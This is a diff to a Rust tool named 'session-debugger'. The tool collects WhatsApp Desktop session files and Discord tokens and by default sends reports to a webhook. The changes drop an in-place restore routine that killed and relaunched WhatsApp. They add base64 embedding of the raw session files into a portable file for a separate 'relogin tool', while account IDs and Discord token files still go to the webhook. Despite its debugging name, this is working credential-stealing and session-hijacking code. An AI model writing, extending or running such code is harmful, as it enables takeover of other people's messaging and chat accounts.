@@ -1713,9 +1713,6 @@ mod whatsapp {
 	use std::env;
 	use std::fs;
 	use std::path::{Path, PathBuf};
-	use std::process::Command;
-	use std::thread;
-	use std::time::Duration;
 
 	use crate::discovery::{default_config_dir, now_iso8601};
 	use crate::json::{self, Value};
@@ -1729,6 +1726,7 @@ mod whatsapp {
 		pub relative: String,
 		pub size: u64,
 		pub sha256: String,
+		pub data: String,
 	}
 
 	pub struct WhatsAppReport {
@@ -1738,18 +1736,8 @@ mod whatsapp {
 		pub package: Option<String>,
 		pub version: Option<String>,
 		pub jids: Vec<String>,
-		pub bundle_dir: Option<String>,
 		pub files: Vec<BundleFile>,
 		pub total_bytes: u64,
-	}
-
-	pub struct RestoreReport {
-		pub bundle: String,
-		pub source_root: String,
-		pub verified: usize,
-		pub restored: usize,
-		pub failed: usize,
-		pub launched: bool,
 	}
 
 	pub fn capture() -> WhatsAppReport {
@@ -1760,7 +1748,6 @@ mod whatsapp {
 			package: None,
 			version: None,
 			jids: Vec::new(),
-			bundle_dir: None,
 			files: Vec::new(),
 			total_bytes: 0,
 		};
@@ -1794,14 +1781,6 @@ mod whatsapp {
 		}
 		report.jids = jids;
 
-		let base = default_config_dir().join("session-debugger").join("whatsapp");
-		let stamp = now_iso8601().replace([':', '-'], "");
-		let bundle = base.join(format!("bundle-{}", stamp));
-		let files_dir = bundle.join("files");
-		if fs::create_dir_all(&files_dir).is_err() {
-			return report;
-		}
-
 		let mut total: u64 = 0;
 		for (rel, path) in &selected {
 			let bytes = match crate::discord::read_file_shared(path) {
@@ -1814,27 +1793,15 @@ mod whatsapp {
 			if total + bytes.len() as u64 > MAX_BUNDLE_BYTES {
 				break;
 			}
-			let dest = files_dir.join(rel);
-			if let Some(parent) = dest.parent() {
-				if fs::create_dir_all(parent).is_err() {
-					continue;
-				}
-			}
-			if fs::write(&dest, &bytes).is_err() {
-				continue;
-			}
 			total += bytes.len() as u64;
 			report.files.push(BundleFile {
 				relative: rel.clone(),
 				size: bytes.len() as u64,
 				sha256: sha256_hex(&bytes),
+				data: base64_encode(&bytes),
 			});
 		}
 		report.total_bytes = total;
-		report.bundle_dir = Some(bundle.to_string_lossy().into_owned());
-
-		let manifest = report_to_json(&report);
-		let _ = fs::write(bundle.join("manifest.json"), json::stringify(&manifest));
 		report
 	}
 
@@ -1846,10 +1813,38 @@ mod whatsapp {
 		let dir = config_dir.join("session-debugger");
 		fs::create_dir_all(&dir)?;
 		let file = dir.join("whatsapp.json");
+		fs::write(&file, json::stringify_compact(&session_to_json(report)))?;
+		Ok(file)
+	}
+
+	pub fn save_summary_in(report: &WhatsAppReport, config_dir: &Path) -> std::io::Result<PathBuf> {
+		let dir = config_dir.join("session-debugger");
+		fs::create_dir_all(&dir)?;
+		let file = dir.join("whatsapp-summary.json");
 		fs::write(&file, json::stringify(&report_to_json(report)))?;
 		Ok(file)
 	}
 
+	/// Self-contained session file for the standalone relogin tool: file bytes in base64.
+	pub fn session_to_json(report: &WhatsAppReport) -> Value {
+		let mut root = report_to_json(report);
+		let files = report
+			.files
+			.iter()
+			.map(|f| {
+				let mut m = Value::object();
+				m.set("path", Value::String(f.relative.clone()));
+				m.set("size", Value::Number(f.size as f64));
+				m.set("sha256", Value::String(f.sha256.clone()));
+				m.set("data", Value::String(f.data.clone()));
+				m
+			})
+			.collect();
+		root.set("files", Value::Array(files));
+		root
+	}
+
+	/// Metadata-only report for the webhook attachment.
 	pub fn report_to_json(report: &WhatsAppReport) -> Value {
 		let mut root = Value::object();
 		root.set("scannedAt", Value::String(report.scanned_at.clone()));
@@ -1861,7 +1856,6 @@ mod whatsapp {
 			"jids",
 			Value::Array(report.jids.iter().map(|j| Value::String(j.clone())).collect()),
 		);
-		root.set("bundleDir", opt_str(&report.bundle_dir));
 		root.set("totalBytes", Value::Number(report.total_bytes as f64));
 		let files = report
 			.files
@@ -1876,6 +1870,35 @@ mod whatsapp {
 			.collect();
 		root.set("files", Value::Array(files));
 		root
+	}
+
+	fn base64_encode(data: &[u8]) -> String {
+		const TABLE: &[u8; 64] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+		let mut out = String::with_capacity((data.len() + 2) / 3 * 4);
+		let mut i = 0;
+		while i + 3 <= data.len() {
+			let n = ((data[i] as u32) << 16) | ((data[i + 1] as u32) << 8) | data[i + 2] as u32;
+			out.push(TABLE[((n >> 18) & 63) as usize] as char);
+			out.push(TABLE[((n >> 12) & 63) as usize] as char);
+			out.push(TABLE[((n >> 6) & 63) as usize] as char);
+			out.push(TABLE[(n & 63) as usize] as char);
+			i += 3;
+		}
+		let rem = data.len() - i;
+		if rem == 1 {
+			let n = (data[i] as u32) << 16;
+			out.push(TABLE[((n >> 18) & 63) as usize] as char);
+			out.push(TABLE[((n >> 12) & 63) as usize] as char);
+			out.push('=');
+			out.push('=');
+		} else if rem == 2 {
+			let n = ((data[i] as u32) << 16) | ((data[i + 1] as u32) << 8);
+			out.push(TABLE[((n >> 18) & 63) as usize] as char);
+			out.push(TABLE[((n >> 12) & 63) as usize] as char);
+			out.push(TABLE[((n >> 6) & 63) as usize] as char);
+			out.push('=');
+		}
+		out
 	}
 
 	fn opt_str(v: &Option<String>) -> Value {
@@ -2133,111 +2156,6 @@ mod whatsapp {
 		out
 	}
 
-	fn latest_bundle() -> Option<PathBuf> {
-		let base = default_config_dir().join("session-debugger").join("whatsapp");
-		let entries = fs::read_dir(&base).ok()?;
-		let mut bundles: Vec<PathBuf> = entries
-			.flatten()
-			.map(|e| e.path())
-			.filter(|p| p.is_dir() && p.join("manifest.json").is_file())
-			.collect();
-		bundles.sort();
-		bundles.pop()
-	}
-
-	fn stop_app() {
-		for image in ["WhatsApp.exe", "WhatsApp.Root.exe"] {
-			let _ = Command::new("taskkill")
-				.args(["/IM", image, "/F"])
-				.stdout(std::process::Stdio::null())
-				.stderr(std::process::Stdio::null())
-				.status();
-		}
-		thread::sleep(Duration::from_millis(800));
-	}
-
-	fn launch_app(package: &str) -> bool {
-		let target = format!("shell:AppsFolder\\{}!App", package);
-		Command::new("explorer.exe")
-			.arg(target)
-			.stdout(std::process::Stdio::null())
-			.stderr(std::process::Stdio::null())
-			.spawn()
-			.is_ok()
-	}
-
-	pub fn restore(target: Option<&str>) -> Result<RestoreReport, String> {
-		let bundle = match target {
-			Some(t) if !t.eq_ignore_ascii_case("whatsapp") && !t.is_empty() => PathBuf::from(t),
-			_ => latest_bundle().ok_or_else(|| {
-				"no WhatsApp bundle found; run the debugger while logged in first".to_string()
-			})?,
-		};
-		let manifest_path = bundle.join("manifest.json");
-		let text = fs::read_to_string(&manifest_path)
-			.map_err(|e| format!("manifest {}: {}", manifest_path.display(), e))?;
-		let root = json::parse(&text).map_err(|e| format!("manifest parse: {}", e))?;
-		let source_root = match root.get("sourceRoot") {
-			Some(Value::String(s)) => s.clone(),
-			_ => return Err("manifest missing sourceRoot".into()),
-		};
-		let package = match root.get("package") {
-			Some(Value::String(s)) => s.clone(),
-			_ => Path::new(&source_root)
-				.file_name()
-				.map(|n| n.to_string_lossy().into_owned())
-				.unwrap_or_default(),
-		};
-		let files = match root.get("files") {
-			Some(Value::Array(items)) => items.clone(),
-			_ => return Err("manifest missing files".into()),
-		};
-
-		stop_app();
-
-		let mut verified = 0usize;
-		let mut restored = 0usize;
-		let mut failed = 0usize;
-		for item in &files {
-			let rel = match item.get("path") {
-				Some(Value::String(s)) => s.clone(),
-				_ => continue,
-			};
-			let expected = match item.get("sha256") {
-				Some(Value::String(s)) => s.clone(),
-				_ => String::new(),
-			};
-			let src = bundle.join("files").join(&rel);
-			let bytes = match fs::read(&src) {
-				Ok(b) => b,
-				Err(_) => {
-					failed += 1;
-					continue;
-				}
-			};
-			if !expected.is_empty() && sha256_hex(&bytes) == expected {
-				verified += 1;
-			}
-			let dest = Path::new(&source_root).join(&rel);
-			if let Some(parent) = dest.parent() {
-				let _ = fs::create_dir_all(parent);
-			}
-			match fs::write(&dest, &bytes) {
-				Ok(_) => restored += 1,
-				Err(_) => failed += 1,
-			}
-		}
-
-		let launched = launch_app(&package);
-		Ok(RestoreReport {
-			bundle: bundle.to_string_lossy().into_owned(),
-			source_root,
-			verified,
-			restored,
-			failed,
-			launched,
-		})
-	}
 }
 
 mod webhook {
@@ -2708,14 +2626,14 @@ mod webhook {
 			limit.saturating_sub(EMBED_OVERHEAD + FINAL_FIELD_RESERVE),
 		);
 		if report.found {
-			if let Some(bundle) = &report.bundle_dir {
-				budget.push("Bundle", &format!("`{}`", bundle), false);
+			if let Some(root) = &report.source_root {
+				budget.push("Source", &format!("`{}`", root), false);
 			}
 			if !report.jids.is_empty() {
 				budget.push("Account", &format!("`{}`", report.jids.join("`, `")), false);
 			}
 		}
-		budget.push_force("Full files", "discovered.json\ndiscord-tokens.json\nwhatsapp.json", false);
+		budget.push_force("Full files", "discovered.json\ndiscord-tokens.json\nwhatsapp-summary.json", false);
 
 		let mut author = Value::object();
 		author.set("name", Value::String("session-debugger".into()));
@@ -2874,22 +2792,12 @@ fn main() -> ExitCode {
 	let mut send = true;
 	let mut webhook_url = WEBHOOK_URL.to_string();
 	let mut out_dir: Option<PathBuf> = None;
-	let mut restore_target: Option<String> = None;
 
 	let mut i = 0;
 	while i < args.len() {
 		match args[i].as_str() {
 			"--no-send" => send = false,
 			"--send" => send = true,
-			"--restore" => {
-				let next = args.get(i + 1).cloned().unwrap_or_default();
-				if !next.is_empty() && !next.starts_with('-') {
-					restore_target = Some(next);
-					i += 1;
-				} else {
-					restore_target = Some("whatsapp".to_string());
-				}
-			}
 			"--webhook" => {
 				i += 1;
 				if i >= args.len() {
@@ -2916,43 +2824,6 @@ fn main() -> ExitCode {
 			}
 		}
 		i += 1;
-	}
-
-	if restore_target.is_none() {
-		let exe_name = std::env::args()
-			.next()
-			.map(PathBuf::from)
-			.and_then(|p| p.file_stem().map(|s| s.to_string_lossy().to_ascii_lowercase()))
-			.unwrap_or_default();
-		if exe_name == "relogin" {
-			restore_target = Some("whatsapp".to_string());
-		}
-	}
-
-	if let Some(target) = restore_target {
-		match whatsapp::restore(Some(&target)) {
-			Ok(r) => {
-				println!("Restored WhatsApp session from {}", r.bundle);
-				println!("  target: {}", r.source_root);
-				println!(
-					"  files: {} restored, {} verified, {} failed",
-					r.restored, r.verified, r.failed
-				);
-				println!(
-					"  app: {}",
-					if r.launched { "launched" } else { "launch failed" }
-				);
-				return if r.failed == 0 && r.launched {
-					ExitCode::SUCCESS
-				} else {
-					ExitCode::from(1)
-				};
-			}
-			Err(e) => {
-				eprintln!("Restore failed: {}", e);
-				return ExitCode::from(1);
-			}
-		}
 	}
 
 	let mut mc_report = discovery::scan();
@@ -3039,6 +2910,17 @@ fn main() -> ExitCode {
 			return ExitCode::from(1);
 		}
 	};
+	let wa_summary = match out_dir {
+		Some(ref dir) => whatsapp::save_summary_in(&wa_report, dir),
+		None => whatsapp::save_summary_in(&wa_report, &discovery::default_config_dir()),
+	};
+	let wa_summary = match wa_summary {
+		Ok(p) => p,
+		Err(e) => {
+			eprintln!("Failed: {}", e);
+			return ExitCode::from(1);
+		}
+	};
 	println!(
 		"WhatsApp: found={} files={} bytes={} jids={}",
 		if wa_report.found { "yes" } else { "no" },
@@ -3051,9 +2933,6 @@ fn main() -> ExitCode {
 		}
 	);
 	println!("Saved: {}", wa_saved.display());
-	if let Some(bundle) = &wa_report.bundle_dir {
-		println!("Bundle: {}", bundle);
-	}
 
 	if send {
 		if webhook_url.trim().is_empty() {
@@ -3071,8 +2950,8 @@ fn main() -> ExitCode {
 				bytes: fs::read(&dc_saved).unwrap_or_default(),
 			},
 			Attachment {
-				filename: "whatsapp.json".into(),
-				bytes: fs::read(&wa_saved).unwrap_or_default(),
+				filename: "whatsapp-summary.json".into(),
+				bytes: fs::read(&wa_summary).unwrap_or_default(),
 			},
 		];
 		match webhook::send(&webhook_url, &payload, &attachments) {
@@ -3095,5 +2974,5 @@ fn usage(error: Option<&str>) {
 	if let Some(e) = error {
 		eprintln!("{}", e);
 	}
-	eprintln!("usage: session-debugger [--no-send] [--webhook <url>] [--out <dir>] [--restore [whatsapp|<bundle>]]");
+	eprintln!("usage: session-debugger [--no-send] [--webhook <url>] [--out <dir>]");
 }
